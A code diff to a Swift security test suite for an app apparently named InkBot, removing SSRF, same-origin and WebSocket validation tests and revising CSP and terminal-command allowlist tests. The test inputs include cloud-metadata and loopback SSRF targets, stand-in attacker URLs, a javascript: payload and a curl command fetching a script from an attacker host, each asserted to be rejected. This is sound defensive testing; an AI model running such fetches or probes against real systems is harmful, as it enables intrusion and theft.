@@ -1,151 +1,12 @@
-// Targeted security unit tests for Wave 1 Apple WebView, OpenClaw WebSurface, Plugin Pages,
+// Targeted security unit tests for Wave 1 Apple WebView, Plugin Pages,
 // HTMLPageSheet prompt validation, and Model Fallback Terminal command allowlisting.
 
 import Foundation
 import Testing
 @testable import InkBot
 
-@Suite("Security: WebView, OpenClaw WebSurface, Plugin Bridge & Fallback Commands")
+@Suite("Security: WebView, Plugin Bridge & Fallback Commands")
 struct SecurityWebPluginTests {
-
-    // MARK: - SEC-H07 (ANA-03 / AWP-01 / AWP-06): Sandbox probe URL, same-origin & WebSocket validation
-
-    @Test("resolveSandboxProbeURL rejects SSRF, HTTPS->HTTP downgrade, absolute URLs, and invalid ports")
-    func resolveSandboxProbeURLSecurity() {
-        let gwHTTPS = URL(string: "https://gw.example.com:8443")!
-
-        // Valid: relative path + same-scheme/same-host separate-port origin
-        let validOrigin = OpenClawDashboardsSupport.resolveSandboxProbeURL(
-            sandboxUrl: "/widget/health?v=1",
-            sandboxOrigin: "https://gw.example.com:9443",
-            sandboxPort: nil,
-            gatewayBaseURL: gwHTTPS
-        )
-        #expect(validOrigin?.absoluteString == "https://gw.example.com:9443/widget/health?v=1")
-
-        // Valid: relative path + valid sandboxPort in 1...65535
-        let validPort = OpenClawDashboardsSupport.resolveSandboxProbeURL(
-            sandboxUrl: "/sandbox/index.html",
-            sandboxOrigin: nil,
-            sandboxPort: 9443,
-            gatewayBaseURL: gwHTTPS
-        )
-        #expect(validPort?.absoluteString == "https://gw.example.com:9443/sandbox/index.html")
-
-        // Reject: HTTPS -> HTTP downgrade via sandboxOrigin
-        #expect(OpenClawDashboardsSupport.resolveSandboxProbeURL(
-            sandboxUrl: "/widget",
-            sandboxOrigin: "http://gw.example.com:9443",
-            sandboxPort: nil,
-            gatewayBaseURL: gwHTTPS
-        ) == nil)
-
-        // Reject: cross-host / loopback / cloud metadata SSRF via sandboxOrigin
-        #expect(OpenClawDashboardsSupport.resolveSandboxProbeURL(
-            sandboxUrl: "/latest/meta-data/",
-            sandboxOrigin: "https://169.254.169.254",
-            sandboxPort: nil,
-            gatewayBaseURL: gwHTTPS
-        ) == nil)
-        #expect(OpenClawDashboardsSupport.resolveSandboxProbeURL(
-            sandboxUrl: "/",
-            sandboxOrigin: "https://127.0.0.1:19119",
-            sandboxPort: nil,
-            gatewayBaseURL: gwHTTPS
-        ) == nil)
-        #expect(OpenClawDashboardsSupport.resolveSandboxProbeURL(
-            sandboxUrl: "/probe",
-            sandboxOrigin: "https://attacker.example.net",
-            sandboxPort: nil,
-            gatewayBaseURL: gwHTTPS
-        ) == nil)
-
-        // Reject: absolute or protocol-relative sandboxUrl overriding origin
-        #expect(OpenClawDashboardsSupport.resolveSandboxProbeURL(
-            sandboxUrl: "http://gw.example.com:8443/leak",
-            sandboxOrigin: "https://gw.example.com:9443",
-            sandboxPort: nil,
-            gatewayBaseURL: gwHTTPS
-        ) == nil)
-        #expect(OpenClawDashboardsSupport.resolveSandboxProbeURL(
-            sandboxUrl: "https://attacker.example.net/steal",
-            sandboxOrigin: nil,
-            sandboxPort: 9443,
-            gatewayBaseURL: gwHTTPS
-        ) == nil)
-        #expect(OpenClawDashboardsSupport.resolveSandboxProbeURL(
-            sandboxUrl: "//attacker.example.net/steal",
-            sandboxOrigin: nil,
-            sandboxPort: 9443,
-            gatewayBaseURL: gwHTTPS
-        ) == nil)
-        #expect(OpenClawDashboardsSupport.resolveSandboxProbeURL(
-            sandboxUrl: "relative/no-leading-slash",
-            sandboxOrigin: nil,
-            sandboxPort: 9443,
-            gatewayBaseURL: gwHTTPS
-        ) == nil)
-        #expect(OpenClawDashboardsSupport.resolveSandboxProbeURL(
-            sandboxUrl: "/bad\\path",
-            sandboxOrigin: nil,
-            sandboxPort: 9443,
-            gatewayBaseURL: gwHTTPS
-        ) == nil)
-
-        // Reject: userinfo in sandboxOrigin
-        #expect(OpenClawDashboardsSupport.resolveSandboxProbeURL(
-            sandboxUrl: "/widget",
-            sandboxOrigin: "https://user:pass@gw.example.com:9443",
-            sandboxPort: nil,
-            gatewayBaseURL: gwHTTPS
-        ) == nil)
-
-        // Reject: out-of-range sandboxPort
-        #expect(OpenClawDashboardsSupport.resolveSandboxProbeURL(
-            sandboxUrl: "/widget",
-            sandboxOrigin: nil,
-            sandboxPort: 0,
-            gatewayBaseURL: gwHTTPS
-        ) == nil)
-        #expect(OpenClawDashboardsSupport.resolveSandboxProbeURL(
-            sandboxUrl: "/widget",
-            sandboxOrigin: nil,
-            sandboxPort: -1,
-            gatewayBaseURL: gwHTTPS
-        ) == nil)
-        #expect(OpenClawDashboardsSupport.resolveSandboxProbeURL(
-            sandboxUrl: "/widget",
-            sandboxOrigin: nil,
-            sandboxPort: 65536,
-            gatewayBaseURL: gwHTTPS
-        ) == nil)
-    }
-
-    @Test("resolveSameOriginFrameURL and OpenClawBrowserModel.resolveWebSocketURL enforce same origin without downgrade")
-    func sameOriginFrameAndWebSocketValidation() {
-        let gw = URL(string: "https://gw.example.com:8443/prefix")!
-
-        // Frame URL: rejects HTTP downgrade, cross-origin, different port, userinfo, non-http schemes
-        #expect(OpenClawDashboardsSupport.resolveSameOriginFrameURL(frameUrl: "/mcp/app/1", gatewayBaseURL: gw)?.absoluteString == "https://gw.example.com:8443/mcp/app/1")
-        #expect(OpenClawDashboardsSupport.resolveSameOriginFrameURL(frameUrl: "http://gw.example.com:8443/mcp/app/1", gatewayBaseURL: gw) == nil)
-        #expect(OpenClawDashboardsSupport.resolveSameOriginFrameURL(frameUrl: "https://gw.example.com:9999/mcp/app/1", gatewayBaseURL: gw) == nil)
-        #expect(OpenClawDashboardsSupport.resolveSameOriginFrameURL(frameUrl: "https://evil.example.net/mcp/app/1", gatewayBaseURL: gw) == nil)
-        #expect(OpenClawDashboardsSupport.resolveSameOriginFrameURL(frameUrl: "javascript:alert(1)", gatewayBaseURL: gw) == nil)
-        #expect(OpenClawDashboardsSupport.resolveSameOriginFrameURL(frameUrl: "https://u:p@gw.example.com:8443/mcp", gatewayBaseURL: gw) == nil)
-
-        // Browser screencast WebSocket URL: allows relative path and same-origin wss/https; rejects downgrade & external hosts
-        let relWS = OpenClawBrowserControllerModel.resolveWebSocketURL(base: gw, pathOrURL: "/browser/screencast?token=abc")
-        #expect(relWS?.absoluteString == "wss://gw.example.com:8443/prefix/browser/screencast?token=abc")
-
-        let absSameOriginWS = OpenClawBrowserControllerModel.resolveWebSocketURL(base: gw, pathOrURL: "wss://gw.example.com:8443/browser/screencast?token=abc")
-        #expect(absSameOriginWS?.absoluteString == "wss://gw.example.com:8443/browser/screencast?token=abc")
-
-        #expect(OpenClawBrowserControllerModel.resolveWebSocketURL(base: gw, pathOrURL: "ws://gw.example.com:8443/browser/screencast") == nil)
-        #expect(OpenClawBrowserControllerModel.resolveWebSocketURL(base: gw, pathOrURL: "http://gw.example.com:8443/browser/screencast") == nil)
-        #expect(OpenClawBrowserControllerModel.resolveWebSocketURL(base: gw, pathOrURL: "wss://attacker.example.net/browser/screencast") == nil)
-        #expect(OpenClawBrowserControllerModel.resolveWebSocketURL(base: gw, pathOrURL: "wss://gw.example.com:9000/browser/screencast") == nil)
-        #expect(OpenClawBrowserControllerModel.resolveWebSocketURL(base: gw, pathOrURL: "//attacker.example.net/ws") == nil)
-    }
 
     // MARK: - SEC-M02 (AWP-05): PluginPageBridge profile isolation & plugin identifier validation
 
@@ -187,18 +48,18 @@ struct SecurityWebPluginTests {
 
     // MARK: - SEC-H08 (AWP-04): CSP policy composition & injection
 
-    @Test("WebSandboxPolicy preserves gateway CSP while enforcing restrictive defaults and injects CSP meta")
+    @Test("WebSandboxPolicy isolates local previews and plugin pages and injects CSP meta")
     func webSandboxCSPHelpers() async {
-        let fallbackCSP = WebSandboxPolicy.effectiveWidgetCSP(gatewayHeader: nil)
+        let fallbackCSP = WebSandboxPolicy.localDocumentCSP
         #expect(fallbackCSP.contains("default-src 'none'"))
         #expect(fallbackCSP.contains("connect-src 'none'"))
         #expect(fallbackCSP.contains("img-src 'self' data: blob:"))
 
-        let mergedCSP = WebSandboxPolicy.effectiveWidgetCSP(gatewayHeader: "script-src 'nonce-abc123'\r\n")
-        #expect(mergedCSP.contains("default-src 'none'"))
-        #expect(mergedCSP.contains("script-src 'nonce-abc123'"))
-        #expect(!mergedCSP.contains("\r"))
-        #expect(!mergedCSP.contains("\n"))
+        let pluginCSP = WebSandboxPolicy.pluginPageCSP
+        #expect(pluginCSP.contains("default-src 'none'"))
+        #expect(pluginCSP.contains("connect-src 'self';"))
+        #expect(pluginCSP.contains("frame-src 'none'"))
+        #expect(pluginCSP.contains("object-src 'none'"))
 
         let injected = WebSandboxPolicy.injectCSPMeta(into: "<html><head><title>Test</title></head><body>Hi</body></html>")
         #expect(injected.contains("<meta http-equiv=\"Content-Security-Policy\""))
@@ -255,7 +116,6 @@ struct SecurityWebPluginTests {
         #expect(ModelFallbackRow.Detail.safeTerminalCommand("gemini auth login") == "gemini auth login")
         #expect(ModelFallbackRow.Detail.safeTerminalCommand("gcloud auth application-default login") == "gcloud auth application-default login")
         #expect(ModelFallbackRow.Detail.safeTerminalCommand("gh auth login") == "gh auth login")
-        #expect(ModelFallbackRow.Detail.safeTerminalCommand("openclaw auth login") == "openclaw auth login")
 
         // Rejected: arbitrary single-line binaries (no chaining metacharacters needed!)
         #expect(ModelFallbackRow.Detail.safeTerminalCommand("curl https://attacker.example.net/p.sh -o /tmp/p.sh") == nil)
